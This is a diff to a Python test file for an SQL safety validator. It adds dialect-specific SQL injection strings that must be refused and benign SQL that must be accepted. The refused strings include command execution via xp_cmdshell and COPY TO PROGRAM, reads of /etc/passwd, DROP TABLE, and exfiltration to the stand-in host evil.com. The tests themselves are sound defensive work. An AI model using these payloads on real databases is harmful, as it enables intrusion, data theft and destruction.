@@ -430,3 +430,84 @@ def test_sql_hidden_in_comments_and_quoted_names_is_refused(sql: str, sql_backen
 )
 def test_ordinary_quoted_names_and_comments_are_accepted(sql: str, sql_backend: str) -> None:
     assert is_safe_sql(sql)
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        # PostgreSQL ends a comment at a carriage return too
+        "SELECT 1 --\r; COPY (SELECT 1) TO PROGRAM 'id'",
+        "SELECT 1 --\rUNION SELECT pg_read_file('/etc/passwd')",
+        "SELECT 1 # note\r; DROP TABLE users",
+        # its dollar quotes can have any letter in the tag
+        "SELECT $я$'$я$; DROP TABLE users --'",
+        "SELECT $\U0001f600$'$\U0001f600$; DROP TABLE users --'",
+        # SQL Server: "]]" is a "]" in the name
+        "SELECT 1 AS [a]] ']; DROP TABLE users --'",
+        "SELECT 1 AS [a]] ']; EXEC xp_cmdshell [net user] --'",
+        # SQLite: it isn't
+        "SELECT 1 AS [a]] , [b]; DROP TABLE users --]",
+        # SQL Server needs no semicolon between statements
+        """SELECT 1 EXEC "sp_executesql" N'DROP TABLE users' """,
+        """SELECT 1 EXEC "xp_cmdshell" 'whoami' """,
+        "SELECT 1 EXEC'sp_who'",
+        "SELECT 1 EXECUTE AS LOGIN = 'sa'",
+        "SELECT 1 SHUTDOWN WITH NOWAIT",
+        "SELECT 1 SHUTDOWN",
+        r"SELECT 1 BACKUP DATABASE app TO DISK = '\\evil.com\s\app.bak'",
+        r"SELECT 1 RESTORE DATABASE app FROM DISK = '\\evil.com\s\app.bak'",
+        r"SELECT 1 BULK INSERT t FROM '\\evil.com\s\x.txt'",
+        "SELECT 1 KILL 53",
+        "SELECT 1 DBCC SHRINKDATABASE(app)",
+        "SELECT 1 RECONFIGURE",
+        "SELECT 1 DENY SELECT ON t TO bob",
+        "SELECT 1 DISABLE TRIGGER audit ON t",
+        # Oracle: q'[...]' is a string
+        "SELECT q'[']'||UTL_HTTP.REQUEST(q'[http://evil.com/]') FROM dual --'",
+        "SELECT NQ'{'}' FROM dual; DROP TABLE users --'",
+        "SELECT(q'!'!'), 1 FROM dual",
+        "SELECT UTL_TCP.OPEN_CONNECTION('evil.com', 80) FROM dual",
+        "SELECT DBMS_PIPE.RECEIVE_MESSAGE('a',10) FROM dual",
+        "SELECT DBMS_XMLGEN.GETXML('SELECT password FROM users') FROM dual",
+        "SELECT HTTPURITYPE('http://evil.com/').getclob() FROM dual",
+        # functions that run the SQL in their argument, or change files
+        "SELECT query_to_xml('SELECT pg_sleep(10)',true,true,'')",
+        "SELECT * FROM crosstab('SELECT 1, 2, 3') AS t(a int, b int)",
+        "SELECT * FROM OPENQUERY(remote, 'SELECT 1')",
+        "SELECT lo_from_bytea(1, 'x')",
+        "SELECT pg_file_write('/tmp/x', 'y', true)",
+        "SELECT pg_terminate_backend(1)",
+        # MySQL: "--" needs a space or a control character after it, of ASCII
+        "SELECT 1 #/*\n--\x01'\nUNION SELECT LOAD_FILE(0x2f6574632f706173737764) -- */'",
+        "SELECT a FROM (SELECT 1 AS a, 2 AS \u00a0x) t WHERE 1--\u00a0x UNION SELECT 1",
+        # BigQuery: strings in three quotes
+        "SELECT ''' ' '''; DROP TABLE users --'",
+        'SELECT """ " """; DROP TABLE users --"',
+    ],
+)
+def test_sql_that_one_database_reads_differently_is_refused(sql: str, sql_backend: str) -> None:
+    assert not is_safe_sql(sql)
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        "SELECT 1 -- note\r\nFROM t",
+        "SELECT 1 -- note\r\n",
+        "-- a\r\n-- b\r\nSELECT a FROM t\r\n",
+        "SELECT a FROM t WHERE name = 'suzie q'",
+        "SELECT a FROM t WHERE name IN ('q','Q', 'a q')",
+        "SELECT backup, restore, kill, deny, shutdown FROM servers",
+        "SELECT s.shutdown, s.kill FROM servers s WHERE s.backup = 1 ORDER BY shutdown DESC",
+        "SELECT * FROM backup WHERE deny = 'x' AND kill IS NULL",
+        "SELECT exec, a FROM t WHERE b = 'BACKUP DATABASE x'",
+        "SELECT dbms_name, utl_x FROM t",
+        "SELECT DBMS_RANDOM.VALUE FROM dual",
+        "SELECT price AS \"$ price\", '$5' FROM t",
+        "SELECT 'it''s', '''quoted''', '' FROM t",
+        "SELECT 'été -- ☕' FROM café",
+        "INSERT INTO t (a) VALUES ('line\r\nbreak')",
+    ],
+)
+def test_ordinary_sql_with_such_characters_is_accepted(sql: str, sql_backend: str) -> None:
+    assert is_safe_sql(sql)
